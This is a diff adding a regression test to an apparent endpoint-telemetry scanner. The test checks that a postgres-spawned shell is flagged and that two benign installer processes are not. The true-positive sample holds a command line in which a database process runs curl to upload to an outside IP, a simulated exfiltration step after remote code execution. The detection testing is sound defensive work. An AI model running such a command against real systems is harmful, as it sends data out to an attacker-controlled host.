@@ -452,3 +452,64 @@ def test_cloudtrail_raw_sigv4_ec2_assumerole_and_urlencoded_imds_tp_and_tn(tmp_p
         encoding="utf-8",
     )
     assert scan_telemetry_file(tn_ec2) == []
+
+
+def test_mizan_chain_postgres_rce_and_edr_installer_hygiene(tmp_path: Path) -> None:
+    """AIR-DS-2026-001 regressions: postgres->dash RCE fires web_parent_shell_spawn; needrestart/MdeInstallerWrapper do not FP."""
+    import json
+
+    tp_pg = tmp_path / "pg_rce_tp.jsonl"
+    tp_pg.write_text(
+        json.dumps(
+            {
+                "timestamp": "2026-12-06T19:11:27Z",
+                "source_host": "lnx01",
+                "actor": "postgres",
+                "event_type": "process_exec",
+                "surface": "endpoint",
+                "parent_process": "postgres",
+                "process": "dash",
+                "command_line": "sh -c -- 'curl -s -m 8 http://203.0.113.10/upload'",
+                "action": "process_create",
+            }
+        )
+        + "\n",
+        encoding="utf-8",
+    )
+    res_pg = scan_telemetry_file(tp_pg)
+    assert res_pg and "web_parent_shell_spawn" in res_pg[0].reasons
+
+    tn_edr = tmp_path / "edr_benign_tn.jsonl"
+    tn_edr.write_text(
+        "\n".join(
+            json.dumps(r)
+            for r in [
+                {
+                    "timestamp": "2026-12-05T10:31:51Z",
+                    "source_host": "k8s01",
+                    "actor": "root",
+                    "event_type": "process_exec",
+                    "surface": "endpoint",
+                    "parent_process": "bash",
+                    "process": "python3",
+                    "command_line": "python3 src/MdeInstallerWrapper.py --workspaceId 00000000-0000-0000-0000-000000000000 --status",
+                    "action": "process_create",
+                },
+                {
+                    "timestamp": "2026-12-05T10:32:10Z",
+                    "source_host": "k8s01",
+                    "actor": "root",
+                    "event_type": "process_exec",
+                    "surface": "endpoint",
+                    "parent_process": "dpkg",
+                    "process": "sh",
+                    "command_line": "/bin/sh /usr/lib/needrestart/dpkg-status",
+                    "action": "process_create",
+                },
+            ]
+        )
+        + "\n",
+        encoding="utf-8",
+    )
+    assert scan_telemetry_file(tn_edr) == []
+
